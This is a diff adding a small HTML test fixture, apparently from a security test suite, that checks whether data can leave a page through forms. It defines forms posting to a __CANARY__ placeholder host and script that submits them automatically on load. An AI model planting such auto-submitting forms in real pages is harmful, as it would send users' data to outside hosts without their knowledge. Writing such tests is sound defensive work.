@@ -1,0 +1,8 @@
+<!-- t3-attack {"row": "Data leaves by a form", "type": "html", "scripts": true, "attack": "submit, requestSubmit, button click, formaction"} -->
+<form id="f" action="__CANARY__/form-submit" method="post"><input name="k" value="v"><button id="b" formaction="__CANARY__/formaction">go</button></form>
+<form id="g" action="__CANARY__/form-get"><input name="k" value="v"></form>
+<script>
+try { document.getElementById("f").submit(); } catch (e) {}
+try { document.getElementById("g").requestSubmit(); } catch (e) {}
+try { document.getElementById("b").click(); } catch (e) {}
+</script>
